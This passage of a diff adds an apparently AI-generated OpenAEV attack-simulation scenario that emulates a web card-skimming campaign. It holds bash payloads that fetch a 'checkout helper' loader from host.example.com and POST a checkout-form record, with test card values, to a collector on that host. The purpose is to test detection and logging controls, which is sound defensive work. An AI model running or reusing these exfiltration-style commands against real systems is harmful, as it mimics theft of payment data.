+        "injector_contract_payload": {
+          "command_content": "#!/bin/bash\n# Emulates a checkout page pulling a helper script from a third-party host.\nHOST=\"host.example.com\"\nURL=\"https://${HOST}/static/checkout-helper/v1/loader.js\"\nREFERER=\"https://${HOST}/cart/payment\"\nUA=\"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\necho \"[+] REQUEST=GET url=${URL}\"\necho \"[+] REFERER=${REFERER}\"\nRESP=$(curl -sS -i -m 15 -A \"${UA}\" -H \"Referer: ${REFERER}\" -H \"Accept: application/javascript\" \"${URL}\" 2>&1)\nRC=$?\nif [ ${RC} -eq 0 ]; then\n  echo \"[+] STATUS=$(printf '%s' \"${RESP}\" | head -n 1 | tr -d '\\r')\"\n  echo \"[+] BODY_HEAD=$(printf '%s' \"${RESP}\" | tail -n +2 | head -c 200 | tr -d '\\r\\n')\"\nelse\n  echo \"[+] STATUS=NO_RESPONSE curl_exit=${RC}\"\n  echo \"[+] DETAIL=$(printf '%s' \"${RESP}\" | head -c 200 | tr -d '\\r\\n')\"\nfi\necho \"[+] REQUEST_COMPLETE=1\"\nexit 0",
+          "command_executor": "bash",
+          "payload_arguments": [],
+          "payload_cleanup_command": "#!/bin/bash\necho \"[+] CLEANUP=DONE\"\nexit 0",
+          "payload_cleanup_executor": "bash",
+          "payload_description": "Sends one GET request for a checkout helper script path, https://host.example.com/static/checkout-helper/v1/loader.js, carrying a Referer header pointing at a cart payment page and a browser User-Agent, then prints the status line and the first bytes of the response. On a host serving such a loader the response body is the target-specific loader script; on another host the request returns that host's answer for an unknown path. Replace host.example.com in the command with a web host you are authorized to test.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "LOGGING"
+          ],
+          "payload_expected_security_platforms": {
+            "DETECTION": [
+              "EDR",
+              "XDR",
+              "SIEM",
+              "NDR"
+            ],
+            "LOGGING": [
+              "EDR",
+              "XDR",
+              "SIEM",
+              "NDR"
+            ]
+          },
+          "payload_external_id": "435cd9e6-79eb-5595-a44e-93a998e0c795",
+          "payload_id": "e5ee49d3-ecd9-5402-b5c8-0646fdd8744c",
+          "payload_name": "Checkout helper script requested from an outside host",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Linux"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Linux"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [
+          "05c87d1f-b6a4-5bdf-93a3-30581f59a50a"
+        ],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "2. Request a checkout helper script from an outside host under a cart-page referer"
+    },
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "asset_groups": [
+          "3a34d6b1-7dc7-4ef1-9c6b-9a99a784edad"
+        ],
+        "expectations": [
+          {
+            "expectation_description": "A control reports the endpoint posting a record of checkout form fields to a host outside the site.",
+            "expectation_expectation_group": false,
+            "expectation_name": "Checkout form data posted to an outside host is detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_description": null,
+            "expectation_expectation_group": false,
+            "expectation_expected_security_platform_types": [
+              "EDR",
+              "NDR",
+              "SIEM",
+              "XDR"
+            ],
+            "expectation_expiration_time": 3600,
+            "expectation_is_multi_selectable": false,
+            "expectation_is_predefined": true,
+            "expectation_name": "Logging",
+            "expectation_order": null,
+            "expectation_score": 100,
+            "expectation_type": "LOGGING"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 240,
+      "inject_depends_on": [],
+      "inject_description": "Runs a command on the endpoint that sends one POST request to https://host.example.com/collect/checkout-session whose JSON body carries a fixed record under checkout-form field names (cardholder, card number, expiry, security code, email), filled with the documented test values 4111111111111111 and 123 and an example.com address, then prints the status line of the response. The campaign encrypts the captured form fields with an RSA key and sends them to its own collector; this step sends the same shape of record to a host outside the site so that an egress control sees a checkout record leaving for an outside collector. Replace host.example.com in the command with a web host you are authorized to test.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "d4cbb1cc-be5d-5a32-9b6b-ef4635e75cf3",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "b16253ee-6f47-5832-9692-43024698d2ba",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "NDR",
+                    "SIEM",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "NDR",
+                    "SIEM",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Logging",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "LOGGING"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Checkout form record posted to an outside host",
+            "fr": "Checkout form record posted to an outside host"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Linux"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": "Adversaries may abuse command and script interpreters to execute commands, scripts, or binaries. These interfaces and languages provide ways of interacting with computer systems and are a common feature across many different platforms. Most systems come with some built-in command-line interface and scripting capabilities, for example, macOS and Linux distributions include some flavor of [Unix Shell](https://attack.mitre.org/techniques/T1059/004) while Windows installations include the [Windows Command Shell](https://attack.mitre.org/techniques/T1059/003) and [PowerShell](https://attack.mitre.org/techniques/T1059/001).\n\nThere are also cross-platform interpreters such as [Python](https://attack.mitre.org/techniques/T1059/006), as well as those commonly associated with client applications such as [JavaScript](https://attack.mitre.org/techniques/T1059/007) and [Visual Basic](https://attack.mitre.org/techniques/T1059/005).\n\nAdversaries may abuse these technologies in various ways as a means of executing arbitrary commands. Commands and scripts can be embedded in [Initial Access](https://attack.mitre.org/tactics/TA0001) payloads delivered to victims as lure documents or as secondary payloads downloaded from an existing C2. Adversaries may also execute commands through interactive terminals/shells, as well as utilize various [Remote Services](https://attack.mitre.org/techniques/T1021) in order to achieve remote Execution.(Citation: Powershell Remote Commands)(Citation: Cisco IOS Software Integrity Assurance - Command History)(Citation: Remote Shell Execution in Python)",
+            "attack_pattern_external_id": "T1059",
+            "attack_pattern_id": "2aabd62c-a8ae-5027-b445-9e2ee053c620",
+            "attack_pattern_kill_chain_phases": [],
+            "attack_pattern_name": "Command and Scripting Interpreter"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"b16253ee-6f47-5832-9692-43024698d2ba\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"NDR\",\"SIEM\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"NDR\",\"SIEM\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Logging\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"LOGGING\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Checkout form record posted to an outside host\",\"fr\":\"Checkout form record posted to an outside host\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Linux\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "b16253ee-6f47-5832-9692-43024698d2ba",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Checkout form record posted to an outside host",
+          "fr": "Checkout form record posted to an outside host"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "#!/bin/bash\n# Emulates a checkout page posting captured form fields to a collection endpoint.\nHOST=\"host.example.com\"\nURL=\"https://${HOST}/collect/checkout-session\"\nBODY='{\"sid\":\"checkout-emulation-0001\",\"cardholder\":\"TEST CARDHOLDER\",\"card_number\":\"4111111111111111\",\"expiry\":\"12/30\",\"cvv\":\"123\",\"email\":\"test-cardholder@example.com\"}'\necho \"[+] REQUEST=POST url=${URL}\"\nRESP=$(curl -sS -i -m 15 -X POST -H \"Content-Type: application/json\" -H \"Referer: https://${HOST}/cart/payment\" --data \"${BODY}\" \"${URL}\" 2>&1)\nRC=$?\nif [ ${RC} -eq 0 ]; then\n  echo \"[+] STATUS=$(printf '%s' \"${RESP}\" | head -n 1 | tr -d '\\r')\"\nelse\n  echo \"[+] STATUS=NO_RESPONSE curl_exit=${RC}\"\n  echo \"[+] DETAIL=$(printf '%s' \"${RESP}\" | head -c 200 | tr -d '\\r\\n')\"\nfi\necho \"[+] POST_COMPLETE=1\"\nexit 0",
+          "command_executor": "bash",
+          "payload_arguments": [],
+          "payload_cleanup_command": "#!/bin/bash\necho \"[+] CLEANUP=DONE\"\nexit 0",
+          "payload_cleanup_executor": "bash",
+          "payload_description": "Sends one POST request to https://host.example.com/collect/checkout-session whose JSON body carries a fixed record under checkout-form field names (cardholder, card number, expiry, security code, email), filled with the documented test values 4111111111111111 and 123 and an example.com address, then prints the status line of the response. The campaign encrypts the captured form fields and sends them to its own collector; this step sends the same shape of record to a host outside the site so that an egress control sees it. Replace host.example.com in the command with a web host you are authorized to test.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "LOGGING"
+          ],
+          "payload_expected_security_platforms": {
+            "DETECTION": [
+              "EDR",
+              "XDR",
+              "SIEM",
+              "NDR"
+            ],
+            "LOGGING": [
+              "EDR",
+              "XDR",
+              "SIEM",
+              "NDR"
+            ]
+          },
+          "payload_external_id": "e0f61983-ad2d-54ff-9b4d-33df8654058c",
+          "payload_id": "b6418541-c8f6-5e15-bdd6-49aabc781d84",
+          "payload_name": "Checkout form record posted to an outside host",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Linux"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Linux"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [
+          "05c87d1f-b6a4-5bdf-93a3-30581f59a50a"
+        ],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "3. Post a checkout form record to a collection endpoint on an outside host"
+    }
+  ],
+  "scenario_organizations": [],
+  "scenario_tags": [
+    {
+      "tag_color": "#8e44ad",
+      "tag_id": "04603b95-dec4-5a08-b22b-0c4948c207c4",
+      "tag_name": "requires:openaev_implant"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "05c87d1f-b6a4-5bdf-93a3-30581f59a50a",
+      "tag_name": "ai generated"
+    },
+    {
+      "tag_color": "#10b981",
+      "tag_id": "3cd37e0d-a400-57a3-8303-8c7e9bdbfcdf",
+      "tag_name": "platform:linux"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "6b1c2a5c-efce-5d63-b8eb-27f6d228e2f0",
+      "tag_name": "executor:bash"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "70d074c5-e88f-5323-89b5-3bbc7a628eb2",
+      "tag_name": "technique:t1041"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "75e569ca-ef06-5299-abfc-1cfb4a61532b",
+      "tag_name": "technique:t1059.007"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "93c4029b-ba84-5795-9fce-b76feb35ee4f",
+      "tag_name": "technique:t1573"
+    },
+    {
+      "tag_color": "#00b1ff",
+      "tag_id": "e1844315-ef40-50cc-81a1-6207d5ff9db3",
+      "tag_name": "threat:quickfetch"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "e4f07fe6-5636-55a2-9eba-4148b0698eaf",
+      "tag_name": "technique:t1195.002"
+    }
+  ],
+  "scenario_teams": [],
+  "scenario_users": [],
+  "scenario_variables": []
+}
